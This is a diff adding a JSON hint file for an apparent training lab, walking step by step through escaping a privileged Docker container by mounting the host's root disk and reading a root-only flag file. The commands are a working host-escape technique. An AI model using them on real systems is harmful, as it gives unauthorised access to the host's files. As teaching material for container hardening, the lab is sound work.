@@ -1,0 +1,37 @@
+[
+  {
+    "title": "Check who you are",
+    "cmd": "id",
+    "explain": "You are `root` inside the container. That alone is not an escape: the question is what this root is allowed to touch."
+  },
+  {
+    "title": "Read your capabilities",
+    "cmd": "grep CapEff /proc/self/status",
+    "explain": "`CapEff` is all ones: every capability is set. That is the fingerprint of `--privileged` (or `--cap-add ALL`), so the container's root is far closer to the host's root than usual."
+  },
+  {
+    "title": "Look for host devices",
+    "cmd": "ls /dev",
+    "explain": "A normal container sees only a handful of devices. Here you can see `vda`, `vda1` and `vdb`: **the host's disks**, which `--privileged` hands to the container."
+  },
+  {
+    "title": "Find the host's root partition",
+    "cmd": "lsblk",
+    "explain": "`vda1` is the large (59.9G) partition: that is where the host's operating system lives."
+  },
+  {
+    "title": "Mount the host disk",
+    "cmd": "mount /dev/vda1 /mnt",
+    "explain": "With all capabilities and the device visible, mounting needs no exploit at all. No output means it worked."
+  },
+  {
+    "title": "Look in root's home folder",
+    "cmd": "ls /mnt/root",
+    "explain": "You are now browsing the host's filesystem, so `/mnt/root` is the host's `/root`, which holds `flag.txt`."
+  },
+  {
+    "title": "Read the flag",
+    "cmd": "cat /mnt/root/flag.txt",
+    "explain": "The first line of output is the CSL{...} value: copy it into the **Submit flag** box. You just read a root-only file on the host from inside a container, which is why `--privileged` counts as host root."
+  }
+]
